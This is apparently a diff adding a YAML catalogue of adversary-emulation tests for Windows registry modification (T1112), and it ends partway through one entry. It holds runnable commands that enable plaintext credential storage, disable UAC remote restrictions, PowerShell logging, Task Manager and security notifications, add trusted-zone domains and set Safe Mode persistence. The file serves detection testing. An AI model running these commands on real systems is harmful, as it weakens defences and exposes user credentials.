@@ -1,0 +1,1492 @@
+technique_id: T1112
+name: Modify Registry
+platform: windows
+tests:
+- name: Modify Registry of Current User Profile - cmd
+  description: 'Modify the registry of the currently logged in user using reg.exe
+    via cmd console. Upon execution, the message "The operation completed successfully."
+
+    will be displayed. Additionally, open Registry Editor to view the new entry in
+    HKCU\Software\Microsoft\Windows\CurrentVersion\Explorer\Advanced.'
+  command: 'reg add HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Explorer\Advanced
+    /t REG_DWORD /v HideFileExt /d 1 /f
+
+    '
+  cleanup: 'reg delete HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Explorer\Advanced
+    /v HideFileExt /f >nul 2>&1
+
+    '
+  input_arguments: {}
+- name: Modify Registry of Local Machine - cmd
+  description: 'Modify the Local Machine registry RUN key to change Windows Defender
+    executable that should be ran on startup.  This should only be possible when
+
+    CMD is ran as Administrative rights. Upon execution, the message "The operation
+    completed successfully."
+
+    will be displayed. Additionally, open Registry Editor to view the modified entry
+    in HKLM\Software\Microsoft\Windows\CurrentVersion\Run.'
+  command: 'reg add HKEY_LOCAL_MACHINE\Software\Microsoft\Windows\CurrentVersion\Run
+    /t REG_EXPAND_SZ /v SecurityHealth /d #{new_executable} /f
+
+    '
+  cleanup: 'reg delete HKEY_LOCAL_MACHINE\Software\Microsoft\Windows\CurrentVersion\Run
+    /v SecurityHealth /f >nul 2>&1
+
+    '
+  input_arguments:
+    new_executable:
+      description: New executable to run on startup instead of Windows Defender
+      type: string
+      default: calc.exe
+- name: Modify registry to store logon credentials
+  description: 'Sets registry key that will tell windows to store plaintext passwords
+    (making the system vulnerable to clear text / cleartext password dumping).
+
+    Upon execution, the message "The operation completed successfully." will be displayed.
+
+    Additionally, open Registry Editor to view the modified entry in HKLM\SYSTEM\CurrentControlSet\Control\SecurityProviders\WDigest.'
+  command: 'reg add HKLM\SYSTEM\CurrentControlSet\Control\SecurityProviders\WDigest
+    /v UseLogonCredential /t REG_DWORD /d 1 /f
+
+    '
+  cleanup: 'reg add HKLM\SYSTEM\CurrentControlSet\Control\SecurityProviders\WDigest
+    /v UseLogonCredential /t REG_DWORD /d 0 /f >nul 2>&1
+
+    '
+  input_arguments: {}
+- name: Use Powershell to Modify registry to store logon credentials
+  description: 'Sets registry key using Powershell that will tell windows to store
+    plaintext passwords (making the system vulnerable to clear text / cleartext password
+    dumping).
+
+    Open Registry Editor to view the modified entry in HKLM\SYSTEM\CurrentControlSet\Control\SecurityProviders\WDigest.'
+  command: 'Set-ItemProperty -Force -Path  ''HKLM:\SYSTEM\CurrentControlSet\Control\SecurityProviders\WDigest''
+    -Name  ''UseLogonCredential'' -Value ''1'' -ErrorAction Ignore
+
+    '
+  cleanup: 'Set-ItemProperty -Force -Path  ''HKLM:\SYSTEM\CurrentControlSet\Control\SecurityProviders\WDigest''
+    -Name  ''UseLogonCredential'' -Value ''0'' -ErrorAction Ignore
+
+    '
+  input_arguments: {}
+- name: Add domain to Trusted sites Zone
+  description: 'Attackers may add a domain to the trusted site zone to bypass defenses.
+    Doing this enables attacks such as c2 over office365.
+
+    Upon execution, details of the new registry entries will be displayed.
+
+    Additionally, open Registry Editor to view the modified entry in HKCU:\SOFTWARE\Microsoft\Windows\CurrentVersion\Internet
+    Settings\ZoneMap\.
+
+
+    https://www.blackhat.com/docs/us-17/wednesday/us-17-Dods-Infecting-The-Enterprise-Abusing-Office365-Powershell-For-Covert-C2.pdf'
+  command: '$key= "HKCU:\SOFTWARE\Microsoft\Windows\CurrentVersion\Internet Settings\ZoneMap\Domains\#{bad_domain}\"
+
+    $name ="bad-subdomain"
+
+    new-item $key -Name $name -Force
+
+    new-itemproperty $key$name -Name https -Value 2 -Type DWORD;
+
+    new-itemproperty $key$name -Name http  -Value 2 -Type DWORD;
+
+    new-itemproperty $key$name -Name *     -Value 2 -Type DWORD;
+
+    '
+  cleanup: '$key = "HKCU:\SOFTWARE\Microsoft\Windows\CurrentVersion\Internet Settings\ZoneMap\Domains\#{bad_domain}\"
+
+    Remove-item  $key -Recurse -ErrorAction Ignore
+
+    '
+  input_arguments:
+    bad_domain:
+      description: Domain to add to trusted site zone
+      type: string
+      default: bad-domain.com
+- name: Javascript in registry
+  description: 'Upon execution, a javascript block will be placed in the registry
+    for persistence.
+
+    Additionally, open Registry Editor to view the modified entry in HKCU:\Software\Microsoft\Windows\CurrentVersion\Internet
+    Settings.'
+  command: 'New-ItemProperty "HKCU:\Software\Microsoft\Windows\CurrentVersion\Internet
+    Settings" -Name T1112 -Value "<script>"
+
+    '
+  cleanup: 'Remove-ItemProperty "HKCU:\Software\Microsoft\Windows\CurrentVersion\Internet
+    Settings" -Name T1112 -ErrorAction Ignore
+
+    '
+  input_arguments: {}
+- name: Change Powershell Execution Policy to Bypass
+  description: 'Attackers need to change the powershell execution policy in order
+    to run their malicious powershell scripts.
+
+    They can either specify it during the execution of the powershell script or change
+    the registry value for it.'
+  command: 'Set-ExecutionPolicy -ExecutionPolicy Bypass -Scope LocalMachine
+
+    '
+  cleanup: 'try { Set-ExecutionPolicy -ExecutionPolicy #{default_execution_policy}
+    -Scope LocalMachine -Force } catch {}
+
+    '
+  input_arguments:
+    default_execution_policy:
+      description: Specify the default poweshell execution policy
+      type: string
+      default: Default
+- name: BlackByte Ransomware Registry Changes - CMD
+  description: "This task recreates the steps taken by BlackByte ransomware before\
+    \ it worms to other machines.  See \"Preparing to Worm\" section: https://redcanary.com/blog/blackbyte-ransomware/\n\
+    The steps are as follows:\n<ol>\n    <li>1. Elevate Local Privilege by disabling\
+    \ UAC Remote Restrictions</li>\n    <li>2. Enable OS to share network connections\
+    \ between different privilege levels</li>\n    <li>3. Enable long path values\
+    \ for file paths, names, and namespaces to ensure encryption of all file names\
+    \ and paths</li>\n</ol>\nThe registry keys and their respective values will be\
+    \ created upon successful execution."
+  command: 'cmd.exe /c reg add HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System
+    /v LocalAccountTokenFilterPolicy /t REG_DWORD /d 1 /f
+
+    cmd.exe /c reg add HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System
+    /v EnableLinkedConnections /t REG_DWORD /d 1 /f
+
+    cmd.exe /c reg add HKLM\SYSTEM\CurrentControlSet\Control\FileSystem /v LongPathsEnabled
+    /t REG_DWORD /d 1 /f
+
+    '
+  cleanup: 'reg delete HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\
+    /v LocalAccountTokenFilterPolicy /f >nul 2>&1
+
+    reg delete HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\ /v
+    EnableLinkedConnections /f >nul 2>&1
+
+    reg delete HKLM\SYSTEM\CurrentControlSet\Control\FileSystem\ /v LongPathsEnabled
+    /f >nul 2>&1
+
+    '
+  input_arguments: {}
+- name: BlackByte Ransomware Registry Changes - Powershell
+  description: "This task recreates the steps taken by BlackByte ransomware before\
+    \ it worms to other machines via Powershell.  See \"Preparing to Worm\" section:\
+    \ https://redcanary.com/blog/blackbyte-ransomware/\nThe steps are as follows:\n\
+    <ol>\n    <li>1. Elevate Local Privilege by disabling UAC Remote Restrictions</li>\n\
+    \    <li>2. Enable OS to share network connections between different privilege\
+    \ levels</li>\n    <li>3. Enable long path values for file paths, names, and namespaces\
+    \ to ensure encryption of all file names and paths</li>\n</ol>\nThe registry keys\
+    \ and their respective values will be created upon successful execution."
+  command: 'New-ItemProperty "HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System"
+    -Name LocalAccountTokenFilterPolicy -PropertyType DWord -Value 1 -Force
+
+    New-ItemProperty "HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System"
+    -Name EnableLinkedConnections -PropertyType DWord -Value 1 -Force
+
+    New-ItemProperty "HKLM:\SYSTEM\CurrentControlSet\Control\FileSystem" -Name LongPathsEnabled
+    -PropertyType DWord -Value 1 -Force
+
+    '
+  cleanup: 'Remove-ItemProperty "HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System"
+    -Name LocalAccountTokenFilterPolicy -Force -ErrorAction Ignore
+
+    Remove-ItemProperty "HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System"
+    -Name EnableLinkedConnections -Force -ErrorAction Ignore
+
+    Remove-ItemProperty "HKLM:\SYSTEM\CurrentControlSet\Control\FileSystem" -Name
+    LongPathsEnabled -Force -ErrorAction Ignore
+
+    '
+  input_arguments: {}
+- name: Disable Windows Registry Tool
+  description: 'Modify the registry of the currently logged in user using reg.exe
+    via cmd console to disable the windows registry tool to prevent user modifying
+    registry entry.
+
+    See example how Agent Tesla malware abuses this technique: https://any.run/report/ea4ea08407d4ee72e009103a3b77e5a09412b722fdef67315ea63f22011152af/a866d7b1-c236-4f26-a391-5ae32213dfc4#registry'
+  command: 'reg add HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\policies\system
+    /v DisableRegistryTools /t REG_DWORD /d 1 /f
+
+    '
+  cleanup: 'powershell Remove-ItemProperty -Path "HKCU:\Software\Microsoft\Windows\CurrentVersion\policies\system"
+    -Name DisableRegistryTools -ErrorAction Ignore
+
+    '
+  input_arguments: {}
+- name: Disable Windows CMD application
+  description: 'Modify the registry of the currently logged in user using reg.exe
+    via cmd console to disable the windows CMD application.
+
+    See example how Agent Tesla malware abuses this technique: https://any.run/report/ea4ea08407d4ee72e009103a3b77e5a09412b722fdef67315ea63f22011152af/a866d7b1-c236-4f26-a391-5ae32213dfc4#registry'
+  command: 'New-ItemProperty -Path "HKCU:\Software\Policies\Microsoft\Windows\System"
+    -Name DisableCMD -Value 1
+
+    '
+  cleanup: 'Remove-ItemProperty -Path "HKCU:\Software\Policies\Microsoft\Windows\System"
+    -Name DisableCMD -ErrorAction Ignore
+
+    '
+  input_arguments: {}
+- name: Disable Windows Task Manager application
+  description: 'Modify the registry of the currently logged in user using reg.exe
+    via cmd console to disable the windows task manager application.
+
+    See example how Agent Tesla malware abuses this technique: https://any.run/report/ea4ea08407d4ee72e009103a3b77e5a09412b722fdef67315ea63f22011152af/a866d7b1-c236-4f26-a391-5ae32213dfc4#registry'
+  command: 'reg add "HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Policies\System"
+    /v DisableTaskmgr /t REG_DWORD /d 1 /f
+
+    '
+  cleanup: 'reg delete "HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Policies\System"
+    /v DisableTaskmgr /f >nul 2>&1
+
+    '
+  input_arguments: {}
+- name: Disable Windows Notification Center
+  description: 'Modify the registry of the currently logged in user using reg.exe
+    via cmd console to disable the windows notification center.
+
+    See how remcos rat abuses this technique- https://tccontre.blogspot.com/2020/01/remcos-rat-evading-windows-defender-av.html'
+  command: 'reg add HKEY_CURRENT_USER\SOFTWARE\Policies\Microsoft\Windows\Explorer
+    /v DisableNotificationCenter /t REG_DWORD /d 1 /f
+
+    '
+  cleanup: 'reg delete HKEY_CURRENT_USER\SOFTWARE\Policies\Microsoft\Windows\Explorer
+    /v DisableNotificationCenter /f >nul 2>&1
+
+    '
+  input_arguments: {}
+- name: Disable Windows Shutdown Button
+  description: 'Modify the registry of the currently logged in user using reg.exe
+    via cmd console to disable the windows shutdown button.
+
+    See how ransomware abuses this technique- https://www.trendmicro.com/vinfo/us/threat-encyclopedia/malware/ransom.msil.screenlocker.a/'
+  command: 'reg add "HKEY_LOCAL_MACHINE\Software\Microsoft\Windows\CurrentVersion\Policies\System"
+    /v shutdownwithoutlogon /t REG_DWORD /d 0 /f
+
+    '
+  cleanup: 'reg delete "HKEY_LOCAL_MACHINE\Software\Microsoft\Windows\CurrentVersion\Policies\System"
+    /v shutdownwithoutlogon /f >nul 2>&1
+
+    '
+  input_arguments: {}
+- name: Disable Windows LogOff Button
+  description: 'Modify the registry of the currently logged in user using reg.exe
+    via cmd console to disable the windows logoff button.
+
+    See how ransomware abuses this technique- https://www.trendmicro.com/vinfo/be/threat-encyclopedia/search/js_noclose.e/2'
+  command: 'reg add "HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer"
+    /v NoLogOff /t REG_DWORD /d 1 /f
+
+    reg add "HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer"
+    /v StartMenuLogOff /t REG_DWORD /d 1 /f
+
+    '
+  cleanup: 'reg delete "HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer"
+    /v NoLogOff /f >nul 2>&1
+
+    reg delete "HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer"
+    /v StartMenuLogOff /f >nul 2>&1
+
+    '
+  input_arguments: {}
+- name: Disable Windows Change Password Feature
+  description: 'Modify the registry of the currently logged in user using reg.exe
+    via cmd console to disable the windows change password feature.
+
+    See how ransomware abuses this technique- https://www.trendmicro.com/vinfo/us/threat-encyclopedia/malware/ransom_heartbleed.thdobah'
+  command: 'reg add "HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Policies\System"
+    /v DisableChangePassword /t REG_DWORD /d 1 /f
+
+    '
+  cleanup: 'reg delete "HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Policies\System"
+    /v DisableChangePassword /f >nul 2>&1
+
+    '
+  input_arguments: {}
+- name: Disable Windows Lock Workstation Feature
+  description: 'Modify the registry of the currently logged in user using reg.exe
+    via cmd console to disable the windows Lock workstation feature.
+
+    See how ransomware abuses this technique- https://www.bleepingcomputer.com/news/security/in-dev-ransomware-forces-you-do-to-survey-before-unlocking-computer/'
+  command: 'reg add "HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Policies\System"
+    /v DisableLockWorkstation /t REG_DWORD /d 1 /f
+
+    '
+  cleanup: 'reg delete "HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Policies\System"
+    /v DisableLockWorkstation /f >nul 2>&1
+
+    '
+  input_arguments: {}
+- name: Activate Windows NoDesktop Group Policy Feature
+  description: "Modify the registry of the currently logged in user using reg.exe\
+    \ via cmd console to hide all icons on Desktop Group Policy. \nTake note that\
+    \ some Group Policy changes might require a restart to take effect.\nSee how Trojan\
+    \ abuses this technique- https://www.sophos.com/de-de/threat-center/threat-analyses/viruses-and-spyware/Troj~Krotten-N/detailed-analysis"
+  command: 'reg add "HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer"
+    /v NoDesktop /t REG_DWORD /d 1 /f
+
+    '
+  cleanup: 'reg delete "HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer"
+    /v NoDesktop /f >nul 2>&1
+
+    '
+  input_arguments: {}
+- name: Activate Windows NoRun Group Policy Feature
+  description: 'Modify the registry of the currently logged in user using reg.exe
+    via cmd console to Remove Run menu from Start Menu Group Policy.
+
+    Take note that some Group Policy changes might require a restart to take effect.
+
+    See how Trojan abuses this technique- https://www.sophos.com/de-de/threat-center/threat-analyses/viruses-and-spyware/Troj~Krotten-N/detailed-analysis'
+  command: 'reg add "HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer"
+    /v NoRun /t REG_DWORD /d 1 /f
+
+    '
+  cleanup: "reg delete \"HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\\
+    Policies\\Explorer\" /v NoRun /f \n"
+  input_arguments: {}
+- name: Activate Windows NoFind Group Policy Feature
+  description: 'Modify the registry of the currently logged in user using reg.exe
+    via cmd console to Remove Search menu from Start Menu Group Policy.
+
+    Take note that some Group Policy changes might require a restart to take effect.
+
+    See how Trojan abuses this technique- https://www.sophos.com/de-de/threat-center/threat-analyses/viruses-and-spyware/Troj~Krotten-N/detailed-analysis'
+  command: 'reg add "HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer"
+    /v NoFind /t REG_DWORD /d 1 /f
+
+    '
+  cleanup: 'reg delete "HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer"
+    /v NoFind /f >nul 2>&1
+
+    '
+  input_arguments: {}
+- name: Activate Windows NoControlPanel Group Policy Feature
+  description: "Modify the registry of the currently logged in user using reg.exe\
+    \ via cmd console to Disable Control Panel Group Policy. \nTake note that some\
+    \ Group Policy changes might require a restart to take effect.\nSee how Trojan\
+    \ abuses this technique- https://www.sophos.com/de-de/threat-center/threat-analyses/viruses-and-spyware/Troj~Krotten-N/detailed-analysis"
+  command: 'reg add "HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer"
+    /v NoControlPanel /t REG_DWORD /d 1 /f
+
+    '
+  cleanup: 'reg delete "HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer"
+    /v NoControlPanel /f >nul 2>&1
+
+    '
+  input_arguments: {}
+- name: Activate Windows NoFileMenu Group Policy Feature
+  description: "Modify the registry of the currently logged in user using reg.exe\
+    \ via cmd console to Remove File menu from Windows Explorer Group Policy. \nTake\
+    \ note that some Group Policy changes might require a restart to take effect.\n\
+    See how Trojan abuses this technique- https://www.sophos.com/de-de/threat-center/threat-analyses/viruses-and-spyware/Troj~Krotten-N/detailed-analysis"
+  command: 'reg add "HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer"
+    /v NoFileMenu /t REG_DWORD /d 1 /f
+
+    '
+  cleanup: 'reg delete "HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer"
+    /v NoFileMenu /f >nul 2>&1
+
+    '
+  input_arguments: {}
+- name: Activate Windows NoClose Group Policy Feature
+  description: "Modify the registry of the currently logged in user using reg.exe\
+    \ via cmd console to Disable and remove the Shut Down command Group Policy. \n\
+    Take note that some Group Policy changes might require a restart to take effect.\n\
+    See how Trojan abuses this technique- https://www.sophos.com/de-de/threat-center/threat-analyses/viruses-and-spyware/Troj~Krotten-N/detailed-analysis"
+  command: 'reg add "HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer"
+    /v NoClose /t REG_DWORD /d 1 /f
+
+    '
+  cleanup: 'reg delete "HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer"
+    /v NoClose /f >nul 2>&1
+
+    '
+  input_arguments: {}
+- name: Activate Windows NoSetTaskbar Group Policy Feature
+  description: "Modify the registry of the currently logged in user using reg.exe\
+    \ via cmd console to Disable changes to Taskbar and Start Menu Settings Group\
+    \ Policy. \nTake note that some Group Policy changes might require a restart to\
+    \ take effect.\nSee how ransomware abuses this technique- https://www.virustotal.com/gui/file/2d7855bf6470aa323edf2949b54ce2a04d9e38770f1322c3d0420c2303178d91/details"
+  command: 'reg add "HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer"
+    /v NoSetTaskbar /t REG_DWORD /d 1 /f
+
+    '
+  cleanup: 'reg delete "HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer"
+    /v NoSetTaskbar /f >nul 2>&1
+
+    '
+  input_arguments: {}
+- name: Activate Windows NoTrayContextMenu Group Policy Feature
+  description: "Modify the registry of the currently logged in user using reg.exe\
+    \ via cmd console to Disable context menu for taskbar Group Policy. \nTake note\
+    \ that some Group Policy changes might require a restart to take effect.\nSee\
+    \ how ransomware abuses this technique- https://www.virustotal.com/gui/file/2d7855bf6470aa323edf2949b54ce2a04d9e38770f1322c3d0420c2303178d91/details"
+  command: 'reg add "HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer"
+    /v NoTrayContextMenu /t REG_DWORD /d 1 /f
+
+    '
+  cleanup: 'reg delete "HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer"
+    /v NoTrayContextMenu /f >nul 2>&1
+
+    '
+  input_arguments: {}
+- name: Activate Windows NoPropertiesMyDocuments Group Policy Feature
+  description: "Modify the registry of the currently logged in user using reg.exe\
+    \ via cmd console to hide Properties from \"My Documents icon\" Group Policy.\
+    \ \nTake note that some Group Policy changes might require a restart to take effect.\n\
+    See how ransomware abuses this technique- https://www.virustotal.com/gui/file/2d7855bf6470aa323edf2949b54ce2a04d9e38770f1322c3d0420c2303178d91/details"
+  command: 'reg add "HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer"
+    /v NoPropertiesMyDocuments /t REG_DWORD /d 1 /f
+
+    '
+  cleanup: 'reg delete "HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer"
+    /v NoPropertiesMyDocuments /f >nul 2>&1
+
+    '
+  input_arguments: {}
+- name: Hide Windows Clock Group Policy Feature
+  description: "Modify the registry of the currently logged in user using reg.exe\
+    \ via cmd console to Hide Clock Group Policy. \nTake note that some Group Policy\
+    \ changes might require a restart to take effect.\nSee how ransomware abuses this\
+    \ technique- https://www.virustotal.com/gui/file/2d7855bf6470aa323edf2949b54ce2a04d9e38770f1322c3d0420c2303178d91/details"
+  command: 'reg add "HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer"
+    /v HideClock /t REG_DWORD /d 1 /f
+
+    '
+  cleanup: 'reg delete "HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer"
+    /v HideClock /f >nul 2>&1
+
+    '
+  input_arguments: {}
+- name: Windows HideSCAHealth Group Policy Feature
+  description: "Modify the registry of the currently logged in user using reg.exe\
+    \ via cmd console to remove security and maintenance icon Group Policy. \nTake\
+    \ note that some Group Policy changes might require a restart to take effect.\n\
+    See how ransomware abuses this technique- https://www.virustotal.com/gui/file/2d7855bf6470aa323edf2949b54ce2a04d9e38770f1322c3d0420c2303178d91/details"
+  command: 'reg add "HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer"
+    /v HideSCAHealth /t REG_DWORD /d 1 /f
+
+    '
+  cleanup: 'reg delete "HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer"
+    /v HideSCAHealth /f >nul 2>&1
+
+    '
+  input_arguments: {}
+- name: Windows HideSCANetwork Group Policy Feature
+  description: "Modify the registry of the currently logged in user using reg.exe\
+    \ via cmd console to remove the networking icon Group Policy. \nTake note that\
+    \ some Group Policy changes might require a restart to take effect.\nSee how ransomware\
+    \ abuses this technique- https://www.virustotal.com/gui/file/2d7855bf6470aa323edf2949b54ce2a04d9e38770f1322c3d0420c2303178d91/details"
+  command: 'reg add "HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer"
+    /v HideSCANetwork /t REG_DWORD /d 1 /f
+
+    '
+  cleanup: 'reg delete "HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer"
+    /v HideSCANetwork /f >nul 2>&1
+
+    '
+  input_arguments: {}
+- name: Windows HideSCAPower Group Policy Feature
+  description: "Modify the registry of the currently logged in user using reg.exe\
+    \ via cmd console to remove the battery icon Group Policy. \nTake note that some\
+    \ Group Policy changes might require a restart to take effect.\nSee how ransomware\
+    \ abuses this technique- https://www.virustotal.com/gui/file/2d7855bf6470aa323edf2949b54ce2a04d9e38770f1322c3d0420c2303178d91/details"
+  command: 'reg add "HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer"
+    /v HideSCAPower /t REG_DWORD /d 1 /f
+
+    '
+  cleanup: 'reg delete "HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer"
+    /v HideSCAPower /f >nul 2>&1
+
+    '
+  input_arguments: {}
+- name: Windows HideSCAVolume Group Policy Feature
+  description: "Modify the registry of the currently logged in user using reg.exe\
+    \ via cmd console to remove the volume icon Group Policy. \nTake note that some\
+    \ Group Policy changes might require a restart to take effect..\nSee how ransomware\
+    \ abuses this technique- https://www.virustotal.com/gui/file/2d7855bf6470aa323edf2949b54ce2a04d9e38770f1322c3d0420c2303178d91/details"
+  command: 'reg add "HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer"
+    /v HideSCAVolume /t REG_DWORD /d 1 /f
+
+    '
+  cleanup: 'reg delete "HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer"
+    /v HideSCAVolume /f >nul 2>&1
+
+    '
+  input_arguments: {}
+- name: Windows Modify Show Compress Color And Info Tip Registry
+  description: "Modify the registry of the currently logged in user using reg.exe\
+    \ via cmd console to show compress color and show tips feature. \nSee how hermeticwiper\
+    \ uses this technique - https://www.splunk.com/en_us/blog/security/detecting-hermeticwiper.html"
+  command: 'reg  add HKCU\Software\Microsoft\Windows\CurrentVersion\Explorer\Advanced
+    /v ShowInfoTip /t REG_DWORD /d 0 /f
+
+    reg  add HKCU\Software\Microsoft\Windows\CurrentVersion\Explorer\Advanced /v ShowCompColor
+    /t REG_DWORD /d 0 /f
+
+    '
+  cleanup: 'reg delete HKCU\Software\Microsoft\Windows\CurrentVersion\Explorer\Advanced
+    /v ShowInfoTip /f >nul 2>&1
+
+    reg delete HKCU\Software\Microsoft\Windows\CurrentVersion\Explorer\Advanced /v
+    ShowCompColor /f >nul 2>&1
+
+    '
+  input_arguments: {}
+- name: Windows Powershell Logging Disabled
+  description: 'Modify the registry of the currently logged in user using reg.exe
+    via cmd console to disable Powershell Module Logging, Script Block Logging, Transcription
+    and Script Execution
+
+    see https://admx.help/?Category=Windows_10_2016&Policy=Microsoft.Policies.PowerShell::EnableModuleLogging'
+  command: 'reg  add HKCU\Software\Policies\Microsoft\Windows\PowerShell\ModuleLogging
+    /v EnableModuleLogging /t REG_DWORD /d 0 /f
+
+    reg  add HKCU\Software\Policies\Microsoft\Windows\PowerShell\ScriptBlockLogging
+    /v EnableScriptBlockLogging /t REG_DWORD /d 0 /f
+
+    reg  add HKCU\Software\Policies\Microsoft\Windows\PowerShell\Transcription /v
+    EnableTranscripting /t REG_DWORD /d 0 /f
+
+    reg  add HKCU\Software\Policies\Microsoft\Windows\PowerShell /v EnableScripts
+    /t REG_DWORD /d 0 /f
+
+    reg delete HKCU\Software\Policies\Microsoft\Windows\PowerShell /v EnableScripts
+    /f >nul 2>&1
+
+    '
+  cleanup: 'reg delete HKCU\Software\Policies\Microsoft\Windows\PowerShell\ModuleLogging
+    /v EnableModuleLogging /f >nul 2>&1
+
+    reg delete HKCU\Software\Policies\Microsoft\Windows\PowerShell\ScriptBlockLogging
+    /v EnableScriptBlockLogging /f >nul 2>&1
+
+    reg delete HKCU\Software\Policies\Microsoft\Windows\PowerShell\Transcription /v
+    EnableTranscripting /f >nul 2>&1
+
+    '
+  input_arguments: {}
+- name: Windows Add Registry Value to Load Service in Safe Mode without Network
+  description: 'Modify the registry to allow a driver, service, to persist in Safe
+    Mode.
+
+    see https://redcanary.com/blog/tracking-driver-inventory-to-expose-rootkits/ and
+    https://blog.didierstevens.com/2007/03/26/playing-with-safe-mode/ for further
+    details.
+
+    Adding a subkey to Minimal with the name of your service and a default value set
+    to Service, makes that your service will be started when you boot into Safe Mode
+    without networking. The same applies for the Network subkey.'
+  command: 'REG ADD "HKLM\SYSTEM\CurrentControlSet\Control\SafeBoot\Minimal\AtomicSafeMode"
+    /VE /T REG_SZ /F /D "Service"
+
+    '
+  cleanup: 'reg delete "HKLM\SYSTEM\CurrentControlSet\Control\SafeBoot\Minimal\AtomicSafeMode"
+    /f
+
+    '
+  input_arguments: {}
+- name: Windows Add Registry Value to Load Service in Safe Mode with Network
+  description: 'Modify the registry to allow a driver, service, to persist in Safe
+    Mode with networking.
+
+    see https://redcanary.com/blog/tracking-driver-inventory-to-expose-rootkits/ and
+    https://blog.didierstevens.com/2007/03/26/playing-with-safe-mode/ for further
+    details.
+
+    Adding a subkey to Netowrk with the name of your service and a default value set
+    to Service, makes that your service will be started when you boot into Safe Mode
+    with networking.'
+  command: 'REG ADD "HKLM\SYSTEM\CurrentControlSet\Control\SafeBoot\Network\AtomicSafeMode"
+    /VE /T REG_SZ /F /D "Service"
+
+    '
+  cleanup: 'reg delete "HKLM\SYSTEM\CurrentControlSet\Control\SafeBoot\Network\AtomicSafeMode"
+    /f
+
+    '
+  input_arguments: {}
+- name: Disable Windows Toast Notifications
+  description: 'Modify the registry of the currently logged in user using reg.exe
+    via cmd console to disable the windows toast notification.
+
+    See how azorult malware abuses this technique- https://app.any.run/tasks/a6f2ffe2-e6e2-4396-ae2e-04ea0143f2d8/'
+  command: 'reg add HKEY_CURRENT_USER\SOFTWARE\Microsoft\Windows\CurrentVersion\PushNotifications
+    /v ToastEnabled /t REG_DWORD /d 0 /f
+
+    '
+  cleanup: 'reg delete HKEY_CURRENT_USER\SOFTWARE\Microsoft\Windows\CurrentVersion\PushNotifications
+    /v ToastEnabled /f >nul 2>&1
+
+    '
+  input_arguments: {}
+- name: Disable Windows Security Center Notifications
+  description: 'Modify the registry of the currently logged in user using reg.exe
+    via cmd console to disable the windows security center notification.
+
+    See how azorult malware abuses this technique- https://app.any.run/tasks/a6f2ffe2-e6e2-4396-ae2e-04ea0143f2d8/'
+  command: 'reg add HKLM\SOFTWARE\WOW6432Node\Microsoft\Windows\CurrentVersion\ImmersiveShell
+    /v UseActionCenterExperience /t REG_DWORD /d 0 /f
+
+    '
+  cleanup: 'reg delete HKLM\SOFTWARE\WOW6432Node\Microsoft\Windows\CurrentVersion\ImmersiveShell
+    /v UseActionCenterExperience /f >nul 2>&1
+
+    '
+  input_arguments: {}
+- name: Suppress Win Defender Notifications
+  description: 'Modify the registry of the currently logged in user using reg.exe
+    via cmd console to suppress the windows defender notification.
+
